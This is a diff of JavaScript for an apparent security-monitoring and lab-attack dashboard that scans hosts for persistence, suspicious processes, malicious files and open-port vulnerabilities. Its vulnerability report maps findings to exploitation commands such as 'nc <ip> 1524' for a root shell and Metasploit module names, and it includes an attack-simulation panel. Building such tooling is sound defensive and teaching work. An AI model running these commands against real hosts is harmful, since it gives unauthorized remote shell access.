+          return `<tr class="${rc}"><td style="color:var(--tx-lo);font-size:13px;">${i+1}</td>
+            <td style="font-family:var(--f-head);font-weight:700;font-size:14px;color:${nc};">${e.name}</td>
+            <td class="path-cell" title="${e.path||''}">${e.path||'—'}</td>
+            <td><span class="badge badge-neutral">${e.location||'—'}</span></td>
+            <td style="text-align:center;font-family:var(--f-head);font-weight:800;font-size:20px;color:${nc};">${e.risk_score||0}</td>
+            <td style="text-align:center;"><span class="badge ${rb}">${e.risk_level}</span></td></tr>`;}).join('')
+        :'<tr><td colspan="6" style="text-align:center;color:var(--g400);padding:44px;font-family:var(--f-data);">✓ No persistence threats found</td></tr>';
+    }catch(e){tbody.innerHTML=`<tr><td colspan="6" style="text-align:center;color:var(--r300);padding:44px;font-family:var(--f-data);">Error: ${e.message}</td></tr>`;}
+  }
+
+  // ── Processes ─────────────────────────────────────────────
+  async function loadProcesses(ip,type){
+    const tbody=document.getElementById('procs-tbody'),st=document.getElementById('procs-status');
+    tbody.innerHTML='<tr><td colspan="7" style="text-align:center;color:var(--tx-lo);padding:44px;font-family:var(--f-data);">Loading…</td></tr>';
+    st.textContent='Fetching…';
+    try{
+      let procs=ip==='local'?await fetch('/api/processes').then(r=>r.json())
+        :type==='agent'?await fetch(`http://${ip}:5001/processes`).then(r=>r.json()):[];
+      if(!Array.isArray(procs)){tbody.innerHTML='<tr><td colspan="7" style="text-align:center;color:var(--tx-lo);padding:44px;font-family:var(--f-data);">Requires agent on port 5001</td></tr>';return;}
+      const h=procs.filter(p=>p.risk_level==='High').length;
+      st.textContent=`${procs.length} processes · ${h} flagged`;
+      tbody.innerHTML=procs.length
+        ?procs.map(p=>{const rc=riskRowClass(p.risk_level),rb=riskBadgeClass(p.risk_level),nc=riskColor(p.risk_level);
+          const kill=(ip==='local'&&p.risk_level==='High')?`<button class="btn btn-danger btn-sm" onclick="fetch('/action/kill/${p.pid}',{method:'POST'}).then(r=>r.json()).then(d=>showToast(d.success,'Kill',d.message))">Kill</button>`:'—';
+          return `<tr class="${rc}"><td style="font-family:var(--f-data);color:var(--tx-lo);">${p.pid}</td>
+            <td style="font-family:var(--f-head);font-weight:700;font-size:14px;color:${nc};">${p.name||'?'}</td>
+            <td class="path-cell">${p.path||'—'}</td>
+            <td style="font-family:var(--f-data);">${(p.cpu||0).toFixed(1)}%</td>
+            <td style="text-align:center;font-family:var(--f-head);font-weight:800;font-size:20px;color:${nc};">${p.risk_score||0}</td>
+            <td style="text-align:center;"><span class="badge ${rb}">${p.risk_level}</span></td>
+            <td style="text-align:center;">${kill}</td></tr>`;}).join('')
+        :'<tr><td colspan="7" style="text-align:center;color:var(--g400);padding:44px;font-family:var(--f-data);">✓ No suspicious processes</td></tr>';
+    }catch(e){st.textContent='Error: '+e.message;}
+  }
+  document.getElementById('reload-procs-btn').onclick=()=>loadProcesses(currentIP,currentType);
+
+  // ── Files ─────────────────────────────────────────────────
+  async function loadFiles(ip,type){
+    const tbody=document.getElementById('files-tbody'),st=document.getElementById('files-status');
+    tbody.innerHTML='<tr><td colspan="7" style="text-align:center;color:var(--tx-lo);padding:44px;font-family:var(--f-data);">Loading…</td></tr>';
+    st.textContent='Scanning…';
+    try{
+      let files=ip==='local'?await fetch('/api/files').then(r=>r.json())
+        :type==='agent'?await fetch(`http://${ip}:5001/files`).then(r=>r.json()):[];
+      if(!Array.isArray(files)){tbody.innerHTML='<tr><td colspan="7" style="text-align:center;color:var(--tx-lo);padding:44px;font-family:var(--f-data);">Requires agent</td></tr>';return;}
+      const mal=files.filter(f=>f.is_malicious).length;
+      st.textContent=`${files.length} files · ${mal} malicious`;
+      tbody.innerHTML=files.length
+        ?files.map((f,i)=>{const rc=riskRowClass(f.risk_level),rb=riskBadgeClass(f.risk_level),nc=riskColor(f.risk_level);
+          return `<tr class="${rc}"><td style="color:var(--tx-lo);">${i+1}</td>
+            <td style="font-family:var(--f-head);font-weight:700;font-size:14px;color:${nc};">${f.name||'?'}</td>
+            <td class="path-cell">${f.path||'—'}</td>
+            <td style="text-align:center;">${f.is_malicious?'<span class="badge badge-modified">⚠ Malicious</span>':'<span class="badge badge-ok">✓ Clean</span>'}</td>
+            <td style="text-align:center;font-family:var(--f-head);font-weight:800;font-size:20px;color:${nc};">${f.risk_score||0}</td>
+            <td style="text-align:center;"><span class="badge ${rb}">${f.risk_level}</span></td>
+            <td style="font-family:var(--f-data);font-size:12px;color:var(--r300);">${(f.mal_matches||[]).join(' · ')||'—'}</td></tr>`;}).join('')
+        :'<tr><td colspan="7" style="text-align:center;color:var(--g400);padding:44px;font-family:var(--f-data);">✓ No malicious files</td></tr>';
+    }catch(e){st.textContent='Error: '+e.message;}
+  }
+  document.getElementById('reload-files-btn').onclick=()=>loadFiles(currentIP,currentType);
+
+  // ── Vuln scan ─────────────────────────────────────────────
+  let vulnInterval=null;
+  document.getElementById('start-vulnscan-btn').onclick=async function(){
+    const ip=currentIP==='local'?document.getElementById('local-ip').textContent:currentIP;
+    if(!ip||ip==='…'){alert('Enter target IP in Add Machine box first');return;}
+    document.getElementById('vuln-spinner').style.display='inline-block';
+    document.getElementById('vuln-progress').style.display='block';
+    ['vuln-summary-row','ports-section','vulns-section','attack-report'].forEach(id=>document.getElementById(id).style.display='none');
+    document.getElementById('vuln-status').textContent=`Scanning ${ip}…`;
+    await fetch('/api/agentless/start',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({ip})});
+    vulnInterval=setInterval(()=>checkVulnProgress(ip),1200);
+  };
+  async function checkVulnProgress(ip){
+    try{
+      const s=await fetch(`/api/agentless/status/${ip}`).then(r=>r.json());
+      const pct=s.total>0?Math.round((s.progress/s.total)*100):0;
+      document.getElementById('vuln-progress-fill').style.width=pct+'%';
+      document.getElementById('vuln-progress-text').textContent=`Scanning ports… ${s.progress}/${s.total} (${pct}%)`;
+      document.getElementById('vuln-status').textContent=`Scanning… ${pct}%`;
+      if(!s.running&&s.done){clearInterval(vulnInterval);document.getElementById('vuln-spinner').style.display='none';document.getElementById('vuln-progress').style.display='none';loadVulnResults(ip);}
+    }catch(e){}
+  }
+  async function loadVulnResults(ip){
+    try{
+      const r=await fetch(`/api/agentless/result/${ip}`).then(r=>r.json());
+      if(r.error){document.getElementById('vuln-status').textContent='Error: '+r.error;return;}
+      const sc=r.summary||{};
+      if(machineRegistry[ip])machineRegistry[ip].vulnData=r;
+      const lc=r.risk_level==='Critical'?'#ff1744':r.risk_level==='High'?'var(--r300)':r.risk_level==='Medium'?'var(--a300)':'var(--g300)';
+      const cid=ip.replace(/\./g,'-');
+      const g=id=>document.getElementById(id);
+      if(g(`mal-p-${cid}`))g(`mal-p-${cid}`).textContent=sc.open_ports||0;
+      if(g(`mal-v-${cid}`))g(`mal-v-${cid}`).textContent=sc.total_vulns||0;
+      if(g(`mal-s-${cid}`))g(`mal-s-${cid}`).textContent=r.risk_score||0;
+      const dot=document.getElementById('mdot-'+cid);if(dot)dot.className='online-dot';
+      document.getElementById('vuln-status').textContent=`Done · ${sc.open_ports} open ports · ${sc.total_vulns} vulns · Score ${r.risk_score} (${r.risk_level})`;
+      document.getElementById('vuln-summary-row').style.display='grid';
+      document.getElementById('vuln-summary-row').innerHTML=`
+        <div class="sum-item"><div class="sum-val" style="color:var(--c300);">${sc.open_ports}</div><div class="sum-label">Open Ports</div></div>
+        <div class="sum-item"><div class="sum-val" style="color:#ff1744;">${sc.critical}</div><div class="sum-label">Critical</div></div>
+        <div class="sum-item"><div class="sum-val" style="color:var(--r300);">${sc.high}</div><div class="sum-label">High</div></div>
+        <div class="sum-item"><div class="sum-val" style="color:var(--a300);">${sc.medium}</div><div class="sum-label">Medium</div></div>
+        <div class="sum-item"><div class="sum-val" style="color:${lc};">${r.risk_score}</div><div class="sum-label">Risk Score</div></div>`;
+      document.getElementById('ports-section').style.display='block';
+      const DANGER=[23,512,513,514,1524,4444,6667];
+      document.getElementById('ports-grid').innerHTML=r.open_ports.map(p=>
+        `<span class="port-pill ${DANGER.includes(p.port)?'dangerous':''}">
+          ${DANGER.includes(p.port)?'⚠':'●'} ${p.port}/${p.service}</span>`).join('');
+      document.getElementById('vulns-section').style.display='block';
+      const SCMAP={Critical:'badge-critical',High:'badge-high',Medium:'badge-medium',Low:'badge-low',Info:'badge-neutral'};
+      const RCMAP={Critical:'vuln-row-critical',High:'vuln-row-high',Medium:'vuln-row-medium',Low:'vuln-row-low'};
+      document.getElementById('vulns-tbody').innerHTML=r.vulns.length
+        ?r.vulns.map(v=>`<tr class="${RCMAP[v.severity]||''}">
+          <td style="font-family:var(--f-data);font-weight:700;">${v.port}</td>
+          <td><span class="badge badge-neutral" style="font-family:var(--f-data);">${v.service}</span></td>
+          <td style="font-family:var(--f-head);font-weight:700;font-size:13px;">${v.name}</td>
+          <td style="text-align:center;"><span class="badge ${SCMAP[v.severity]||'badge-neutral'}">${v.severity}</span></td>
+          <td style="font-family:var(--f-data);font-size:12px;color:var(--c300);">${v.cve||'N/A'}</td>
+          <td style="font-size:14px;color:var(--tx-mid);">${v.desc}</td>
+          <td style="font-size:13px;color:var(--g300);">${v.fix}</td></tr>`).join('')
+        :'<tr><td colspan="7" style="text-align:center;color:var(--g400);padding:24px;font-family:var(--f-data);">✓ No vulnerabilities</td></tr>';
+      const critHigh=r.vulns.filter(v=>['Critical','High'].includes(v.severity));
+      if(critHigh.length>0){
+        document.getElementById('attack-report').style.display='block';
+        const AMAP={'Telnet Enabled':{cmd:`telnet ${ip} 23`,impact:'Full shell'},'Ingreslock-Backdoor':{cmd:`nc ${ip} 1524`,impact:'Instant root shell'},'Metasploit-Handler':{cmd:`nc ${ip} 4444`,impact:'Active backdoor'},'IRC / UnrealIRCd Backdoor':{cmd:`msf: unreal_ircd_3281_backdoor`,impact:'RCE as root'},'VNC Remote Desktop Open':{cmd:`vncviewer ${ip}:5900`,impact:'Full GUI access'},'RSH Remote Shell':{cmd:`rsh ${ip}`,impact:'Unauth shell'},'AJP Ghostcat Vulnerability':{cmd:`msf: tomcat_ghostcat`,impact:'File read/RCE'}};
+        document.getElementById('attack-cards').innerHTML=critHigh.slice(0,6).map(v=>{const a=AMAP[v.name];
+          return `<div class="attack-card"><div class="attack-title">⚡ ${v.name} — Port ${v.port}</div>
+            <div class="attack-desc">${v.desc}</div>
+            <div class="attack-meta">
+              <span class="badge badge-neutral">Impact: ${a?a.impact:'High — CVE '+v.cve}</span>
+              ${a?`<span class="badge badge-neutral" style="font-family:var(--f-data);font-size:11px;">$ ${a.cmd}</span>`:''}
+            </div></div>`;}).join('');
+      }
+    }catch(e){document.getElementById('vuln-status').textContent='Error: '+e.message;}
+  }
+
+  // ── Attack simulation with animation ─────────────────────
+  window.runAttack=async function(action, label, steps){
+    if(currentIP==='local'){showToast(false,'N/A','Use Dashboard for Windows simulation');return;}
+    const term=document.getElementById('attack-terminal');
+    const ip=currentIP;
+    term.classList.add('attack-active');
+    // Clear terminal
+    term.innerHTML='';
+    // Animate steps
+    const addLine=(text,cls,delay)=>new Promise(r=>setTimeout(()=>{
+      term.innerHTML+=`<div class="${cls||'t-line-dim'}"><span class="t-prompt">[sentinel]$</span> ${text}</div>`;
+      term.scrollTop=term.scrollHeight; r();
+    },delay));
+    await addLine(`TARGET: ${ip}  ACTION: ${action.toUpperCase()}`, 't-line-cmd', 100);
+    await addLine('─'.repeat(50), 't-line-dim', 300);
+    let delay=500;
+    for(const step of steps){
+      await addLine(step, step.includes('✓')?'t-line-ok':step.includes('error')||step.includes('fail')?'t-line-err':'t-line-info', delay);
+      delay+=600;
+    }
+    // Actual API call
+    setTimeout(async()=>{
+      try{
+        const r=await fetch('/api/agent/simulate',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({ip,action})});
+        const d=await r.json();
+        await addLine('─'.repeat(50),'t-line-dim',200);
+        await addLine(d.success?`RESULT: ${d.message||'Success'}`:`ERROR: ${d.message||d.error||'Failed'}`, d.success?'t-line-ok':'t-line-err', 400);
+        term.innerHTML+=`<div><span class="t-prompt">root@${ip}:~#</span><span class="cursor-blink"></span></div>`;
+        term.classList.remove('attack-active');
+        showToast(d.success,d.success?'Attack Simulated':'Failed',d.message||'');
+        if(d.success){
+          setTimeout(()=>loadPersistence(ip,'agent'),1500);
+          // Show victim screen button + open preview
+          if(d.victim_url){
+            const vBtn = document.createElement('div');
+            vBtn.style.cssText='margin-top:12px;';
+            vBtn.innerHTML=`<a href="${d.victim_url}" target="_blank"
+              style="display:inline-block;font-family:var(--f-head);font-size:15px;font-weight:800;
+              letter-spacing:1px;text-transform:uppercase;padding:12px 24px;border-radius:6px;
+              background:rgba(240,62,62,0.15);border:1px solid rgba(240,62,62,0.5);
+              color:var(--r300);text-decoration:none;transition:all 0.2s;
+              box-shadow:0 0 16px rgba(240,62,62,0.2);">
+              ☠ View Victim Screen on ${ip}
+            </a>`;
+            term.parentNode.insertBefore(vBtn, term.nextSibling);
+            setTimeout(()=>vBtn.remove(), 30000);
+          }
+        }
+      }catch(e){
+        term.innerHTML+=`<div class="t-line-err">NETWORK ERROR: ${e.message}</div>`;
+        term.classList.remove('attack-active');
+      }
+    }, delay+200);
+  };
+
+  // ── Comparison charts ─────────────────────────────────────
+  let barChart=null, radarChart=null;
+  window.buildCompare=async function(){
+    const status=document.getElementById('compare-status');
+    status.textContent='Loading data…';
+
+    // Gather all machines
+    const machines=[];
+
+    // This machine
+    try{
+      const d=await fetch('/api/scan').then(r=>r.json());
+      machines.push({
+        name:'Windows (Local)', ip:'local', type:'agent',
+        persist_high: d.filter(e=>e.risk_level==='High').length,
+        persist_med:  d.filter(e=>e.risk_level==='Medium').length,
+        persist_low:  d.filter(e=>e.risk_level==='Low').length,
+        persist_total:d.length,
+        vuln_critical:0, vuln_high:0, vuln_medium:0, vuln_total:0,
+        open_ports:0, score:d.reduce((s,e)=>s+(e.risk_score||0),0), risk_level:'—',
+      });
+    }catch(e){}
+
+    // Known agent machines
+    try{
+      const mdata=await fetch('/api/machines').then(r=>r.json());
+      for(const ip of Object.keys(mdata).filter(k=>k!=='_scanning')){
+        try{
+          const d=await fetch(`/api/machine_scan/${ip}`).then(r=>r.json());
+          const s=d.summary||{};
+          machines.push({
+            name:(mdata[ip].hostname||ip), ip, type:'agent',
+            persist_high:s.high||0, persist_med:s.medium||0, persist_low:s.low||0,
+            persist_total:s.total||0,
+            vuln_critical:0, vuln_high:0, vuln_medium:0, vuln_total:0,
+            open_ports:0, score:s.total_score||0, risk_level:d.summary?.risk_level||'—',
+          });
+        }catch(e){}
+      }
+    }catch(e){}
+
+    // Agentless machines (from registry)
+    for(const [ip,info] of Object.entries(machineRegistry)){
+      if(info.type==='agentless'&&info.vulnData){
+        const v=info.vulnData,sc=v.summary||{};
+        machines.push({
+          name:ip, ip, type:'agentless',
+          persist_high:0, persist_med:0, persist_low:0, persist_total:0,
+          vuln_critical:sc.critical||0, vuln_high:sc.high||0, vuln_medium:sc.medium||0,
+          vuln_total:sc.total_vulns||0, open_ports:sc.open_ports||0,
+          score:v.risk_score||0, risk_level:v.risk_level||'—',
+        });
+      }
+    }
+
+    if(!machines.length){status.textContent='No machine data yet — add machines and run scans first';return;}
+    status.textContent=`${machines.length} machines loaded`;
+
+    const names  = machines.map(m=>m.name);
+    const scores = machines.map(m=>m.score);
+    const COLORS = ['rgba(0,200,83,0.8)','rgba(240,62,62,0.8)','rgba(34,184,207,0.8)','rgba(245,159,0,0.8)','rgba(218,112,214,0.8)'];
+    const BORDER = ['rgba(0,200,83,1)','rgba(240,62,62,1)','rgba(34,184,207,1)','rgba(245,159,0,1)','rgba(218,112,214,1)'];
+
+    // ── Bar chart ──
+    if(barChart)barChart.destroy();
+    const barCtx=document.getElementById('chart-bar').getContext('2d');
+    barChart=new Chart(barCtx,{
+      type:'bar',
+      data:{
+        labels:names,
+        datasets:[
+          {label:'Persistence High', data:machines.map(m=>m.persist_high), backgroundColor:'rgba(240,62,62,0.7)', borderColor:'rgba(240,62,62,1)', borderWidth:1},
+          {label:'Vuln Critical',    data:machines.map(m=>m.vuln_critical), backgroundColor:'rgba(255,23,68,0.7)',  borderColor:'rgba(255,23,68,1)',  borderWidth:1},
+          {label:'Vuln High',        data:machines.map(m=>m.vuln_high),     backgroundColor:'rgba(245,159,0,0.7)', borderColor:'rgba(245,159,0,1)',  borderWidth:1},
+          {label:'Open Ports',       data:machines.map(m=>m.open_ports),    backgroundColor:'rgba(34,184,207,0.5)',borderColor:'rgba(34,184,207,1)', borderWidth:1},
+        ]
+      },
+      options:{
+        responsive:true, maintainAspectRatio:true,
+        plugins:{legend:{labels:{color:'#7da882',font:{family:'Oxanium',size:12}}}},
+        scales:{
+          x:{ticks:{color:'#7da882',font:{family:'JetBrains Mono',size:11}},grid:{color:'rgba(0,200,83,0.06)'}},
+          y:{ticks:{color:'#7da882',font:{family:'JetBrains Mono',size:11}},grid:{color:'rgba(0,200,83,0.06)'},beginAtZero:true}
+        }
+      }
+    });
+
+    // ── Radar chart ──
+    if(radarChart)radarChart.destroy();
+    const radarCtx=document.getElementById('chart-radar').getContext('2d');
+    radarChart=new Chart(radarCtx,{
+      type:'radar',
+      data:{
+        labels:['Persist High','Persist Med','Vuln Critical','Vuln High','Open Ports','Risk Score/10'],
+        datasets:machines.map((m,i)=>({
+          label:m.name,
+          data:[m.persist_high, m.persist_med, m.vuln_critical, m.vuln_high, Math.min(m.open_ports/3,10), Math.min(m.score/5,10)],
+          backgroundColor:COLORS[i%COLORS.length].replace('0.8','0.15'),
+          borderColor:BORDER[i%BORDER.length], borderWidth:2, pointBackgroundColor:BORDER[i%BORDER.length],
+          pointRadius:4,
+        }))
+      },
+      options:{
+        responsive:true, maintainAspectRatio:true,
+        plugins:{legend:{labels:{color:'#7da882',font:{family:'Oxanium',size:12}}}},
+        scales:{r:{
+          ticks:{color:'#5a7260',font:{family:'JetBrains Mono',size:10},backdropColor:'transparent'},
+          grid:{color:'rgba(0,200,83,0.1)'},
+          pointLabels:{color:'#7da882',font:{family:'Oxanium',size:11}},
+          beginAtZero:true,
+        }}
+      }
+    });
+
+    // ── Compare table ──
+    const maxScore=Math.max(...machines.map(m=>m.score),1);
+    const tbody=document.getElementById('compare-tbody');
+    tbody.innerHTML=machines.map(m=>{
+      const isWorst=m.score===maxScore;
+      const sc=m.score;
+      const lc=m.risk_level==='Critical'?'#ff1744':m.risk_level==='High'?'var(--r300)':m.risk_level==='Medium'?'var(--a300)':'var(--g300)';
+      return `<tr style="${isWorst?'background:rgba(240,62,62,0.05);':''}">
+        <td style="font-family:var(--f-head);font-weight:800;font-size:14px;${isWorst?'color:var(--r300);':''}">${m.name}</td>
+        <td><span class="badge badge-neutral" style="font-family:var(--f-data);font-size:11px;">${m.type}</span></td>
+        <td style="text-align:center;font-family:var(--f-data);${m.open_ports>10?'color:var(--r300);':''}">${m.open_ports||'—'}</td>
+        <td style="text-align:center;font-family:var(--f-head);font-weight:800;color:#ff1744;">${m.vuln_critical||'—'}</td>
+        <td style="text-align:center;font-family:var(--f-head);font-weight:800;color:var(--r300);">${m.vuln_high||m.persist_high||'—'}</td>
+        <td style="text-align:center;font-family:var(--f-head);font-weight:800;color:var(--a300);">${m.vuln_medium||m.persist_med||'—'}</td>
+        <td style="text-align:center;font-family:var(--f-data);">${m.vuln_total||m.persist_total||'—'}</td>
+        <td style="text-align:center;font-family:var(--f-head);font-weight:800;font-size:20px;color:${lc};">${sc}</td>
+        <td style="text-align:center;"><span class="badge" style="color:${lc};border-color:${lc};background:${lc}22;">${m.risk_level}</span></td>
+      </tr>`;
+    }).join('');
+  };
+
+  selectMachine('local','agent');
+});
+</script>
+</body>
+</html>
